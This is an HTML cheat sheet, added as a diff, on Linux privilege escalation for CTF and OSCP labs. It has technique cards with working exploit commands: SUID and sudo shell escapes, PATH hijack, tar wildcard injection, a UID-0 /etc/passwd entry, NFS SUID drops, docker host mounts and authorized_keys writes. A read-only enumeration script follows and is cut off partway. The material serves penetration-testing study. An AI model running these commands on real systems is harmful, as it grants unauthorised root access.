@@ -1,0 +1,643 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Linux PrivEsc Cheat Sheet (CTF / OSCP)</title>
+<meta name="claude:search" content="A one-page Linux privilege escalation cheat sheet for CTFs, HackTheBox and OSCP. A sticky left sidebar navigates a numbered attack flowchart, ten technique cards with copy-paste enumeration and exploit commands (SUID, sudo, PATH, cron, capabilities, writable passwd, NFS, groups, SSH, kernel), and a bundled bash enumeration script. Dark near-black palette with green and blue accents, two-column layout, scannable reference styled like an HTB CWES cheat sheet.">
+<style>
+:root{
+  --bg:#0b0e14;--panel:#121722;--panel2:#0f131c;--line:#222a3a;
+  --ink:#e6edf3;--dim:#9aa6b8;--accent:#39d98a;--accent2:#4aa8ff;
+  --code:#0a0d13;--cmdink:#d7e3f4;
+  --t-red:#ff6b6b;--t-blue:#4aa8ff;--t-purple:#c77dff;--t-yellow:#ffd166;
+  --mono:ui-monospace,"JetBrains Mono","SF Mono",Menlo,Consolas,monospace;
+  --sans:system-ui,-apple-system,"Segoe UI",Roboto,Inter,sans-serif;
+}
+*{box-sizing:border-box}
+html{scroll-behavior:smooth;scroll-padding-top:70px}
+body{margin:0;background:var(--bg);color:var(--ink);font-family:var(--sans);font-size:15px;line-height:1.5}
+@media (prefers-reduced-motion:reduce){*,*::before,*::after{animation:none!important;transition:none!important;scroll-behavior:auto!important}}
+a{color:var(--accent2);text-decoration:none}
+a:hover{text-decoration:underline}
+code{font-family:var(--mono)}
+h1,h2,h3{margin:0;line-height:1.2}
+</style>
+</head>
+<body>
+
+<style>
+.top{position:sticky;top:0;z-index:30;background:rgba(11,14,20,.92);backdrop-filter:blur(8px);border-bottom:1px solid var(--line)}
+.top .in{max-width:1180px;margin:0 auto;padding:12px 24px;display:flex;align-items:baseline;gap:12px}
+.top h1{font-size:16px;font-weight:700;color:var(--ink)}
+.top .st{font-size:13px;color:var(--dim)}
+</style>
+<header class="top"><div class="in">
+  <h1>Linux Privilege Escalation</h1>
+  <span class="st">CTF / OSCP cheat sheet</span>
+</div></header>
+
+<style>
+.wrap{max-width:1180px;margin:0 auto;padding:24px;display:grid;grid-template-columns:220px 1fr;gap:28px;align-items:start}
+nav.side{position:sticky;top:70px;background:var(--panel2);border:1px solid var(--line);border-radius:12px;padding:14px 12px;font-size:13.5px}
+nav.side .grp{color:var(--dim);font-size:11px;letter-spacing:.5px;text-transform:uppercase;margin:12px 6px 5px}
+nav.side .grp:first-child{margin-top:0}
+nav.side a{display:block;color:var(--dim);padding:4px 8px;border-radius:6px}
+nav.side a:hover{color:var(--ink);background:#1a2130;text-decoration:none}
+main{min-width:0}
+@media (max-width:860px){
+  .wrap{grid-template-columns:1fr;padding:18px}
+  nav.side{display:none}
+}
+</style>
+<div class="wrap">
+
+<nav class="side">
+  <div class="grp">Start</div>
+  <a href="#flow">Attack flowchart</a>
+  <div class="grp">Techniques</div>
+  <a href="#t-suid">SUID / SGID</a>
+  <a href="#t-sudo">Sudo misconfig</a>
+  <a href="#t-path">PATH hijack</a>
+  <a href="#t-cron">Cron jobs</a>
+  <a href="#t-cap">Capabilities</a>
+  <a href="#t-passwd">Writable /etc/passwd</a>
+  <a href="#t-nfs">NFS no_root_squash</a>
+  <a href="#t-group">Group membership</a>
+  <a href="#t-ssh">SSH keys</a>
+  <a href="#t-kernel">Kernel exploit</a>
+  <div class="grp">Automation</div>
+  <a href="#auto">Enum script</a>
+</nav>
+
+<main>
+
+<style>
+.lede{background:linear-gradient(180deg,var(--panel),var(--panel2));border:1px solid var(--line);border-radius:12px;padding:16px 18px;color:var(--dim)}
+.lede b{color:var(--ink)}
+h2.sec{font-size:20px;color:var(--ink);margin:30px 0 14px;padding-bottom:8px;border-bottom:1px solid var(--line);display:flex;align-items:center;gap:10px}
+h2.sec::before{content:"";width:10px;height:10px;border-radius:3px;background:var(--accent);display:inline-block}
+.sub{color:var(--dim);font-size:13.5px;margin:-6px 0 16px}
+</style>
+<div class="lede">
+  <b>Land as a low-privileged user, leave as UID 0.</b> The loop never changes. Enumerate, spot what is out of place, exploit it, read root.txt. Work the flowchart top to bottom, stop at the first hit, open its card for the commands. Everything runs by hand. The automation at the end only speeds up the enumeration.
+</div>
+
+<style>
+.phase{display:grid;grid-template-columns:44px 1fr;gap:12px;margin:10px 0}
+.phase .num{font-family:var(--mono);color:var(--accent);background:var(--code);border:1px solid var(--line);border-radius:9px;display:flex;align-items:center;justify-content:center;font-size:15px;font-weight:600}
+.phase.start .num{color:var(--ink)}
+.phase.end .num{color:var(--t-red)}
+.pbody{background:var(--panel);border:1px solid var(--line);border-radius:12px;padding:12px 14px}
+.pbody.endb{border-color:#4a2730}
+.pq{font-weight:600;font-size:14.5px;margin-bottom:8px}
+.pbranch{margin-top:8px;font-size:13px;color:var(--dim)}
+.pbranch .yes{color:var(--t-red);font-weight:600}
+.pbranch .yes.ok{color:var(--accent)}
+</style>
+<h2 class="sec" id="flow">The attack flowchart</h2>
+<p class="sub">Cheapest and safest vectors first, kernel exploit last. Each step is one command. A hit sends you to the matching card.</p>
+
+<div class="phase start">
+  <div class="num">0</div>
+  <div class="pbody">
+    <div class="pq">START &middot; orient yourself</div>
+    <div class="cmd"><code>id; whoami; groups; sudo -l; uname -a; cat /etc/os-release</code><button class="copy">copy</button></div>
+    <div class="pbranch">These six answers point at a vector more often than anything else.</div>
+  </div>
+</div>
+<div class="phase">
+  <div class="num">1</div>
+  <div class="pbody">
+    <div class="pq">In a powerful group?</div>
+    <div class="cmd"><code>id   # docker, lxd, lxc, disk, adm, sudo, wheel</code><button class="copy">copy</button></div>
+    <div class="pbranch"><span class="yes">YES &rarr;</span> <a href="#t-group">Group membership</a>. Often root on its own.</div>
+  </div>
+</div>
+<div class="phase">
+  <div class="num">2</div>
+  <div class="pbody">
+    <div class="pq">Any sudo rights?</div>
+    <div class="cmd"><code>sudo -l</code><button class="copy">copy</button></div>
+    <div class="pbranch"><span class="yes">YES &rarr;</span> <a href="#t-sudo">Sudo</a>. Check each allowed binary on GTFOBins.</div>
+  </div>
+</div>
+<div class="phase">
+  <div class="num">3</div>
+  <div class="pbody">
+    <div class="pq">Unusual SUID / SGID binary?</div>
+    <div class="cmd"><code>find / -perm -4000 -type f 2&gt;/dev/null</code><button class="copy">copy</button></div>
+    <div class="pbranch"><span class="yes">YES &rarr;</span> <a href="#t-suid">SUID</a>. A custom one that calls a bare command &rarr; <a href="#t-path">PATH hijack</a>.</div>
+  </div>
+</div>
+<div class="phase">
+  <div class="num">4</div>
+  <div class="pbody">
+    <div class="pq">A dangerous capability?</div>
+    <div class="cmd"><code>getcap -r / 2&gt;/dev/null</code><button class="copy">copy</button></div>
+    <div class="pbranch"><span class="yes">YES &rarr;</span> <a href="#t-cap">Capabilities</a>. cap_setuid on python is instant root.</div>
+  </div>
+</div>
+<div class="phase">
+  <div class="num">5</div>
+  <div class="pbody">
+    <div class="pq">Writable cron script or dir?</div>
+    <div class="cmd"><code>cat /etc/crontab; ls -la /etc/cron.* ; ./pspy64</code><button class="copy">copy</button></div>
+    <div class="pbranch"><span class="yes">YES &rarr;</span> <a href="#t-cron">Cron</a>. A writable script or its folder runs your code as root.</div>
+  </div>
+</div>
+<div class="phase">
+  <div class="num">6</div>
+  <div class="pbody">
+    <div class="pq">Writable sensitive file?</div>
+    <div class="cmd"><code>ls -l /etc/passwd /etc/shadow /etc/sudoers</code><button class="copy">copy</button></div>
+    <div class="pbranch"><span class="yes">YES &rarr;</span> <a href="#t-passwd">Writable /etc/passwd</a>. Add a UID 0 line.</div>
+  </div>
+</div>
+<div class="phase">
+  <div class="num">7</div>
+  <div class="pbody">
+    <div class="pq">NFS export with no_root_squash?</div>
+    <div class="cmd"><code>cat /etc/exports ; showmount -e TARGET</code><button class="copy">copy</button></div>
+    <div class="pbranch"><span class="yes">YES &rarr;</span> <a href="#t-nfs">NFS</a>. Plant a root-owned SUID binary from your box.</div>
+  </div>
+</div>
+<div class="phase">
+  <div class="num">8</div>
+  <div class="pbody">
+    <div class="pq">Reusable SSH keys or creds?</div>
+    <div class="cmd"><code>find / -name id_rsa 2&gt;/dev/null ; cat ~/.bash_history</code><button class="copy">copy</button></div>
+    <div class="pbranch"><span class="yes">YES &rarr;</span> <a href="#t-ssh">SSH keys</a>. Reuse a private key, or write root's authorized_keys.</div>
+  </div>
+</div>
+<div class="phase end">
+  <div class="num">9</div>
+  <div class="pbody endb">
+    <div class="pq">Nothing above, kernel is old?</div>
+    <div class="cmd"><code>uname -r ; searchsploit linux kernel &lt;ver&gt;</code><button class="copy">copy</button></div>
+    <div class="pbranch"><span class="yes">LAST RESORT &rarr;</span> <a href="#t-kernel">Kernel exploit</a>. Can crash the box, so prove nothing else works first.</div>
+  </div>
+</div>
+
+<style>
+.cmd{position:relative;background:var(--code);border:1px solid var(--line);border-radius:9px;padding:9px 70px 9px 11px;margin:0}
+.cmd code{display:block;font-size:13px;color:var(--cmdink);white-space:pre;overflow-x:auto}
+.cmd .tok-c{color:var(--dim)}
+.copy{position:absolute;top:6px;right:6px;background:var(--panel);border:1px solid var(--line);color:var(--dim);border-radius:6px;font-size:11px;font-family:var(--mono);padding:2px 8px;cursor:pointer}
+.copy:hover{color:var(--accent);border-color:#1f5134}
+.copy.done{color:var(--accent);border-color:#1f5134}
+
+.grid{display:grid;grid-template-columns:repeat(auto-fill,minmax(330px,1fr));gap:14px}
+.card{background:var(--panel);border:1px solid var(--line);border-radius:12px;padding:14px 16px;scroll-margin-top:70px}
+.card h3{font-family:var(--mono);font-size:15px;color:var(--ink);display:flex;align-items:baseline;gap:8px}
+.card h3 .n{color:var(--dim);font-size:13px}
+.card h3 .tag{margin-left:auto;font-family:var(--sans);font-size:10.5px;letter-spacing:.4px;text-transform:uppercase;border:1px solid var(--line);border-radius:20px;padding:2px 9px;color:var(--dim)}
+.tag.green{color:var(--accent);border-color:#1f5134}
+.tag.blue{color:var(--t-blue);border-color:#1d3a57}
+.tag.purple{color:var(--t-purple);border-color:#3e2a57}
+.tag.yellow{color:var(--t-yellow);border-color:#4a3c13}
+.tag.red{color:var(--t-red);border-color:#4a2730}
+.row{margin-top:11px}
+.chip{display:inline-block;font-size:10px;font-weight:700;letter-spacing:.5px;padding:2px 7px;border-radius:4px;margin-bottom:5px}
+.chip.find{background:#123021;color:var(--accent)}
+.chip.go{background:#3a1620;color:var(--t-red)}
+.chip.why{background:#33290c;color:var(--t-yellow)}
+.why-text{font-size:13px;color:var(--dim);margin:0}
+.why-text code{color:var(--cmdink)}
+</style>
+<h2 class="sec" id="techniques">Technique cards</h2>
+<p class="sub">Each card is the same three steps: find it, fire it, know why. Commands are copy-paste ready. The why is what lets you spot the vector on a box no tutorial covered.</p>
+<div class="grid">
+
+  <div class="card" id="t-suid">
+    <h3><span class="n">04</span> SUID / SGID <span class="tag green">quick win</span></h3>
+    <div class="row"><span class="chip find">FIND</span>
+      <div class="cmd"><code>find / -perm -4000 -type f 2&gt;/dev/null
+find / -perm -2000 -type f 2&gt;/dev/null</code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip go">EXPLOIT</span>
+      <div class="cmd"><code><span class="tok-c"># match the binary on GTFOBins, e.g. suid find:</span>
+find . -exec /bin/sh -p \; -quit</code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip why">WHY</span>
+      <p class="why-text">The SUID bit makes a file run as its owner. When the owner is root, any shell the binary spawns is a root shell. The <code>-p</code> keeps the privileges.</p></div>
+  </div>
+
+  <div class="card" id="t-sudo">
+    <h3><span class="n">05</span> Sudo misconfig <span class="tag green">quick win</span></h3>
+    <div class="row"><span class="chip find">FIND</span>
+      <div class="cmd"><code>sudo -l</code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip go">EXPLOIT</span>
+      <div class="cmd"><code>sudo vim -c ':!/bin/sh'
+sudo awk 'BEGIN {system("/bin/sh")}'
+<span class="tok-c"># if env_keep keeps LD_PRELOAD:</span>
+sudo LD_PRELOAD=/tmp/x.so &lt;allowed_cmd&gt;</code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip why">WHY</span>
+      <p class="why-text">An editor, pager or interpreter allowed as root was never meant to be a boundary. Its own shell-out feature escapes to root. LD_PRELOAD loads your library into the root process at startup.</p></div>
+  </div>
+
+  <div class="card" id="t-path">
+    <h3><span class="n">06</span> PATH hijack <span class="tag blue">chains SUID</span></h3>
+    <div class="row"><span class="chip find">FIND</span>
+      <div class="cmd"><code><span class="tok-c"># bare command names inside a SUID binary</span>
+strings ./suidbin ; ltrace ./suidbin</code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip go">EXPLOIT</span>
+      <div class="cmd"><code>cd /tmp
+echo '/bin/bash -p' &gt; tar
+chmod +x tar
+export PATH=/tmp:$PATH
+/usr/local/bin/backup   <span class="tok-c"># calls tar</span></code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip why">WHY</span>
+      <p class="why-text">A bare command name is resolved through your PATH. A root binary that calls <code>tar</code> without a full path runs whatever <code>tar</code> you put first on the PATH.</p></div>
+  </div>
+
+  <div class="card" id="t-cron">
+    <h3><span class="n">07</span> Cron jobs <span class="tag blue">common</span></h3>
+    <div class="row"><span class="chip find">FIND</span>
+      <div class="cmd"><code>cat /etc/crontab
+ls -la /etc/cron.d/ /etc/cron.daily/
+./pspy64   <span class="tok-c"># catches hidden/timed jobs</span></code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip go">EXPLOIT</span>
+      <div class="cmd"><code><span class="tok-c"># writable script a root job runs:</span>
+echo 'cp /bin/bash /tmp/rb; chmod +s /tmp/rb' &gt;&gt; job.sh
+<span class="tok-c"># wildcard injection (root runs: tar * ):</span>
+touch -- '--checkpoint=1'
+touch -- '--checkpoint-action=exec=sh shell.sh'</code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip why">WHY</span>
+      <p class="why-text">The job runs as root, so anything you can change about what it executes runs as root. A wildcard hands your crafted filenames into the command as options.</p></div>
+  </div>
+
+  <div class="card" id="t-cap">
+    <h3><span class="n">08</span> Capabilities <span class="tag yellow">often missed</span></h3>
+    <div class="row"><span class="chip find">FIND</span>
+      <div class="cmd"><code>getcap -r / 2&gt;/dev/null</code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip go">EXPLOIT</span>
+      <div class="cmd"><code><span class="tok-c"># cap_setuid on python:</span>
+python3 -c 'import os;os.setuid(0);os.system("/bin/sh")'
+<span class="tok-c"># cap_dac_read_search: read any file, e.g. /etc/shadow</span></code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip why">WHY</span>
+      <p class="why-text">Capabilities split root's power into pieces. cap_setuid lets a process set its own UID to 0. cap_dac_read_search bypasses read checks so you harvest hashes and keys. Neither shows up in a SUID scan.</p></div>
+  </div>
+
+  <div class="card" id="t-passwd">
+    <h3><span class="n">09</span> Writable /etc/passwd <span class="tag green">instant</span></h3>
+    <div class="row"><span class="chip find">FIND</span>
+      <div class="cmd"><code>ls -l /etc/passwd   <span class="tok-c"># look for a w bit</span></code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip go">EXPLOIT</span>
+      <div class="cmd"><code>openssl passwd -1 -salt x pass
+echo 'r00t:&lt;HASH&gt;:0:0:root:/root:/bin/bash' &gt;&gt; /etc/passwd
+su r00t</code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip why">WHY</span>
+      <p class="why-text">Root is UID 0 and nothing more. A line with <code>0:0</code> and a hash you control is a second root account. A hash in field two means you never touch /etc/shadow.</p></div>
+  </div>
+
+  <div class="card" id="t-nfs">
+    <h3><span class="n">10</span> NFS no_root_squash <span class="tag purple">needs own box</span></h3>
+    <div class="row"><span class="chip find">FIND</span>
+      <div class="cmd"><code>showmount -e TARGET
+cat /etc/exports   <span class="tok-c"># look for no_root_squash</span></code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip go">EXPLOIT</span>
+      <div class="cmd"><code><span class="tok-c"># on YOUR box, as root:</span>
+mount -o rw TARGET:/share /mnt
+cp /bin/bash /mnt/rb; chmod +s /mnt/rb
+<span class="tok-c"># on the target:</span>
+/share/rb -p</code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip why">WHY</span>
+      <p class="why-text">no_root_squash keeps your client root identity on the share. A binary you create there lands owned by root with the SUID bit, so running it on the target gives root.</p></div>
+  </div>
+
+  <div class="card" id="t-group">
+    <h3><span class="n">11</span> Group membership <span class="tag green">quick win</span></h3>
+    <div class="row"><span class="chip find">FIND</span>
+      <div class="cmd"><code>id   <span class="tok-c"># docker / lxd / disk / adm</span></code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip go">EXPLOIT</span>
+      <div class="cmd"><code><span class="tok-c"># docker group:</span>
+docker run -v /:/mnt --rm -it alpine chroot /mnt sh
+<span class="tok-c"># disk group: read the raw device</span>
+debugfs /dev/sda1</code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip why">WHY</span>
+      <p class="why-text">These groups hand you a tool that itself runs as, or talks to, root. The docker daemon mounts the whole host filesystem into a container you control.</p></div>
+  </div>
+
+  <div class="card" id="t-ssh">
+    <h3><span class="n">12</span> SSH keys <span class="tag blue">stable shell</span></h3>
+    <div class="row"><span class="chip find">FIND</span>
+      <div class="cmd"><code>find / -name 'id_rsa' -o -name 'id_ed25519' 2&gt;/dev/null
+ls -l /root/.ssh/authorized_keys</code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip go">EXPLOIT</span>
+      <div class="cmd"><code><span class="tok-c"># found key:</span>
+chmod 600 key; ssh -i key root@TARGET
+<span class="tok-c"># writable authorized_keys:</span>
+echo 'ssh-ed25519 AAAA... you' &gt;&gt; /root/.ssh/authorized_keys</code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip why">WHY</span>
+      <p class="why-text">authorized_keys is the access list for an account. A readable private key or a writable authorized_keys is access to its owner. Keys are reused and rarely rotated.</p></div>
+  </div>
+
+  <div class="card" id="t-kernel">
+    <h3><span class="n">13</span> Kernel exploit <span class="tag red">last resort</span></h3>
+    <div class="row"><span class="chip find">FIND</span>
+      <div class="cmd"><code>uname -r
+searchsploit linux kernel &lt;version&gt;</code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip go">EXPLOIT</span>
+      <div class="cmd"><code><span class="tok-c"># match a known-reliable PoC, then:</span>
+gcc exploit.c -o e &amp;&amp; ./e
+<span class="tok-c"># Dirty COW, Dirty Pipe, PwnKit (CVE-2021-4034)</span></code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip why">WHY</span>
+      <p class="why-text">A kernel bug beats every permission model. It is last because it can panic the box, which on the OSCP exam costs you the machine until a reset. Reaching for it early usually means you under-enumerated.</p></div>
+  </div>
+
+</div>
+
+<style>
+.auto{background:var(--panel);border:1px solid var(--line);border-radius:12px;padding:16px 18px}
+.auto p{color:var(--dim);font-size:13.5px}
+.auto .run{font-family:var(--mono);color:var(--accent)}
+.auto table{width:100%;border-collapse:collapse;margin:14px 0;font-size:13px}
+.auto th,.auto td{text-align:left;padding:9px 11px;border-bottom:1px solid var(--line);vertical-align:top}
+.auto th{color:var(--dim);font-weight:600;font-size:11px;letter-spacing:.4px;text-transform:uppercase}
+.auto tbody tr:hover{background:#161d2b}
+.auto td b{color:var(--ink);font-family:var(--mono)}
+details{margin-top:12px;border:1px solid var(--line);border-radius:10px;background:var(--code)}
+summary{cursor:pointer;padding:11px 13px;font-family:var(--mono);font-size:13px;color:var(--accent2);user-select:none}
+summary:hover{color:var(--ink)}
+details[open] summary{border-bottom:1px solid var(--line)}
+.scriptwrap{position:relative}
+.scriptwrap pre{margin:0;border-radius:0 0 10px 10px;max-height:460px;overflow:auto;padding:11px}
+.scriptwrap pre code{font-family:var(--mono);font-size:12.5px;color:var(--cmdink);white-space:pre}
+.scriptwrap .copy{top:12px;right:12px}
+.manual{font-size:12.5px;color:var(--dim);border-left:3px solid var(--t-yellow);padding:7px 12px;margin:12px 0 2px;background:#1a160a;border-radius:0 6px 6px 0}
+</style>
+<h2 class="sec" id="auto">Automation <span style="font-weight:400;font-size:13px;color:var(--dim)">(optional)</span></h2>
+<p class="sub">The flowchart above is the manual drill and always works. This script runs the same checks in one pass and leans on the package database to flag what does not belong on a stock install.</p>
+<div class="auto">
+  <p><span class="run">bash anomaly-enum.sh | tee loot.txt</span> &nbsp; run it on the target as your low-priv user.</p>
+  <p>Generic scanners match known-bad signatures, so a custom binary or a one-off misconfig has no signature and gets buried. This script asks a different question, <span style="color:var(--ink)">what here differs from a clean install of this exact distro</span>, which on a CTF box is usually the planted path itself.</p>
+  <table>
+    <thead><tr><th>Check</th><th>What it surfaces</th></tr></thead>
+    <tbody>
+      <tr><td><b>unowned SUID/SGID</b></td><td>asks the package DB who owns each binary; one that no package owns was placed by a human, the custom-binary vector</td></tr>
+      <tr><td><b>dpkg -V / rpm -Va</b></td><td>files whose contents differ from what the package shipped, so tampered sudoers, cron scripts and binaries</td></tr>
+      <tr><td><b>writable sensitive paths</b></td><td>/etc/passwd, sudoers.d, cron dirs, PATH dirs and authorized_keys you can write</td></tr>
+      <tr><td><b>caps, sudo, groups</b></td><td>cap_setuid, NOPASSWD, LD_PRELOAD in env_keep, and root-equivalent groups</td></tr>
+    </tbody>
+  </table>
+  <p style="font-size:12.5px">Confirm every <span style="color:var(--t-red)">[!]</span> line by hand against its card above. Unowned or modified means worth a look, not confirmed. Package databases have quirks, so a legitimately placed file still needs you to run the actual exploit.</p>
+  <p style="font-size:12.5px">Pair it with LinPEAS for breadth and <code>pspy</code> for time-based cron. Think of this as the "what does not belong" filter and LinPEAS as the full dump.</p>
+  <div class="manual">Prefer to stay manual? Ignore this section entirely. Every command the script runs is already on a card above, one at a time.</div>
+  <details>
+    <summary>&#9654; View / copy anomaly-enum.sh</summary>
+    <div class="scriptwrap">
+      <button class="copy" data-target="scriptbox">copy</button>
+      <pre><code id="scriptbox">#!/usr/bin/env bash
+#
+# anomaly-enum.sh  --  high-signal Linux privesc enumeration for CTF / OSCP
+#
+# Philosophy: don't match known-bad signatures (LinPEAS already does that).
+# Instead surface what is *out of place* relative to a stock install of this
+# distro, using the package database as a ground-truth baseline. On a CTF or
+# OSCP box, the thing that doesn't belong is almost always the intended path.
+#
+# Safe + read-only. No network required. No files written to the target.
+# Usage:  bash anomaly-enum.sh            (run on the target as your low-priv user)
+#         bash anomaly-enum.sh | tee loot.txt
+#
+# Legal: only run against systems you are authorised to test (HTB/PG labs,
+# your own VMs, or an engagement with written permission).
+
+export LC_ALL=C
+RED=$'\e[31m'; YEL=$'\e[33m'; GRN=$'\e[32m'; CYN=$'\e[36m'; BOLD=$'\e[1m'; RST=$'\e[0m'
+# Disable colour if not a terminal
+if [ ! -t 1 ]; then RED=; YEL=; GRN=; CYN=; BOLD=; RST=; fi
+
+hdr()  { printf '\n%s==== %s ====%s\n' "$CYN$BOLD" "$1" "$RST"; }
+flag() { printf '%s[!]%s %s\n' "$RED$BOLD" "$RST" "$1"; }   # investigate this
+note() { printf '%s[*]%s %s\n' "$YEL" "$RST" "$1"; }        # context
+ok()   { printf '%s[+]%s %s\n'  "$GRN" "$RST" "$1"; }       # informational
+
+# ---------------------------------------------------------------------------
+# Detect package manager once; defines owner() and verify()
+# ---------------------------------------------------------------------------
+PKG=none
+if command -v dpkg &gt;/dev/null 2&gt;&amp;1; then PKG=dpkg
+elif command -v rpm &gt;/dev/null 2&gt;&amp;1; then PKG=rpm; fi
+
+# owner &lt;path&gt; -&gt; prints owning package, or nothing if UNOWNED (custom file)
+owner() {
+  case "$PKG" in
+    dpkg) dpkg -S "$1" 2&gt;/dev/null | head -n1 ;;
+    rpm)  rpm -qf "$1" 2&gt;/dev/null | grep -v 'not owned' ;;
+    *)    echo "?" ;;   # unknown: can't decide, treat as inconclusive
+  esac
+}
+
+# is_unowned &lt;path&gt; -&gt; return 0 (true) only if the pkg DB is sure it's unowned
+is_unowned() {
+  [ "$PKG" = none ] &amp;&amp; return 1
+  local o; o=$(owner "$1")
+  [ -z "$o" ]
+}
+
+# ---------------------------------------------------------------------------
+hdr "WHO AM I  (orient)"
+id 2&gt;/dev/null
+note "Groups to get excited about: docker, lxd, lxc, disk, adm, sudo, wheel, shadow"
+for g in docker lxd lxc disk adm shadow; do
+  if id -nG 2&gt;/dev/null | tr ' ' '\n' | grep -qx "$g"; then
+    flag "You are in the '$g' group -- frequently root-equivalent on its own."
+  fi
+done
+
+# ---------------------------------------------------------------------------
+hdr "SUDO RIGHTS  (check GTFOBins for each entry)"
+if command -v sudo &gt;/dev/null 2&gt;&amp;1; then
+  SUDO_OUT=$(sudo -n -l 2&gt;/dev/null)
+  if [ -n "$SUDO_OUT" ]; then
+    printf '%s\n' "$SUDO_OUT"
+    echo "$SUDO_OUT" | grep -q 'NOPASSWD' &amp;&amp; flag "NOPASSWD entries present -- no password needed."
+    echo "$SUDO_OUT" | grep -Eq 'env_keep.*LD_PRELOAD|env_keep.*LD_LIBRARY' &amp;&amp; \
+      flag "LD_PRELOAD/LD_LIBRARY_PATH preserved via env_keep -- shared-library injection."
+    echo "$SUDO_OUT" | grep -q '(ALL.*: ALL.*) ALL' &amp;&amp; flag "Full sudo (ALL) -- straight to root."
+  else
+    note "sudo -l needs a password or returned nothing (try again if you have the password)."
+  fi
+else
+  note "sudo not installed."
+fi
+
+# ---------------------------------------------------------------------------
+hdr "CUSTOM / UNOWNED SUID &amp; SGID BINARIES  (the money check)"
+note "A default SUID binary belongs to a package. One that doesn't was placed here."
+STD_ALLOW='^/(usr/)?s?bin/(passwd|chfn|chsh|newgrp|gpasswd|sudo|su|mount|umount|fusermount[0-9]*|ping|ping6|pkexec|at|crontab|wall|write|expiry|ssh-agent)$'
+found_suid=0
+while IFS= read -r f; do
+  [ -z "$f" ] &amp;&amp; continue
+  found_suid=1
+  if is_unowned "$f"; then
+    flag "UNOWNED SUID (custom binary): $f"
+  elif echo "$f" | grep -Eqv '^/(usr/)?s?bin/|^/usr/lib' ; then
+    flag "SUID in non-standard location: $f"
+  elif echo "$f" | grep -Eq "$STD_ALLOW"; then
+    ok  "stock: $f"
+  else
+    note "SUID worth checking vs GTFOBins: $f"
+  fi
+done &lt; &lt;(find / -perm -4000 -type f 2&gt;/dev/null)
+[ "$found_suid" = 0 ] &amp;&amp; note "No SUID binaries found (unusual)."
+
+echo
+note "SGID binaries (same logic, SGID is rarer as a direct vector):"
+find / -perm -2000 -type f 2&gt;/dev/null | while IFS= read -r f; do
+  if is_unowned "$f"; then flag "UNOWNED SGID (custom): $f"
+  else echo "    $f"; fi
+done
+
+# ---------------------------------------------------------------------------
+hdr "FILE CAPABILITIES"
+if command -v getcap &gt;/dev/null 2&gt;&amp;1; then
+  CAPS=$(getcap -r / 2&gt;/dev/null)
+  if [ -n "$CAPS" ]; then
+    printf '%s\n' "$CAPS"
+    echo "$CAPS" | grep -Eiq 'cap_setuid|cap_setgid'      &amp;&amp; flag "cap_setuid/setgid -&gt; set own UID to 0 (e.g. python/perl = instant root)."
+    echo "$CAPS" | grep -Eiq 'cap_dac_read_search'        &amp;&amp; flag "cap_dac_read_search -&gt; read any file (/etc/shadow)."
+    echo "$CAPS" | grep -Eiq 'cap_dac_override'           &amp;&amp; flag "cap_dac_override -&gt; write any file (/etc/passwd)."
+    echo "$CAPS" | grep -Eiq 'cap_sys_admin|cap_sys_ptrace' &amp;&amp; flag "cap_sys_admin/ptrace -&gt; broad, usually root."
+  else
+    note "No file capabilities set."
+  fi
+else
+  note "getcap not available."
+fi
+
+# ---------------------------------------------------------------------------
+hdr "MODIFIED PACKAGE FILES  (tampered configs / binaries vs stock install)"
+note "'5' in the flags column = file contents differ from what the package shipped."
+case "$PKG" in
+  dpkg)
+    # dpkg -V: columns like '??5??????' ; 'c' lines are config files (often expected)
+    dpkg -V 2&gt;/dev/null | awk '$1 ~ /5/ {print}' | while IFS= read -r line; do
+      path=$(echo "$line" | awk '{print $NF}')
+      if echo "$path" | grep -Eq '^/etc/(sudoers|passwd|shadow|crontab)|cron|/usr/bin|/bin|/sbin'; then
+        flag "modified: $line"
+      else
+        note "modified: $line"
+      fi
+    done
+    ;;
+  rpm)
+    rpm -Va 2&gt;/dev/null | awk '$1 ~ /5/ {print}' | while IFS= read -r line; do
+      flag "modified: $line"
+    done
+    ;;
+  *)
+    note "No dpkg/rpm -- can't baseline-verify. Fall back to LinPEAS + manual checks."
+    ;;
+esac
+
+# ---------------------------------------------------------------------------
+hdr "WRITABLE FILES IN SENSITIVE PLACES  (write = control)"
+note "Anything you can write here is a likely root chain (cron payload, PATH hijack, passwd)."
+# Sensitive individual files
+for f in /etc/passwd /etc/shadow /etc/sudoers; do
+  [ -w "$f" ] &amp;&amp; flag "WRITABLE: $f  -&gt; direct account/root manipulation"
+done
+# Writable dirs/files in high-value trees
+for d in /etc/cron.d /etc/cron.daily /etc/cron.hourly /etc/cron.weekly /etc/cron.monthly \
+         /etc/sudoers.d /etc/init.d /etc/systemd/system /usr/local/bin /usr/local/sbin; do
+  [ -d "$d" ] || continue
+  find "$d" -writable 2&gt;/dev/null | while IFS= read -r w; do
+    flag "WRITABLE in $d: $w"
+  done
+done
+# Writable directories that sit on root's PATH (classic PATH hijack target)
+note "Writable dirs on a privileged PATH enable PATH hijacking:"
+for p in /usr/local/sbin /usr/local/bin /usr/sbin /usr/bin /sbin /bin; do
+  [ -w "$p" ] &amp;&amp; flag "WRITABLE PATH dir: $p"
+done
+
+# ---------------------------------------------------------------------------
+hdr "CRON  (static view -- also run pspy for time-based jobs you can't see)"
+for c in /etc/crontab /etc/cron.d/*; do
+  [ -f "$c" ] || continue
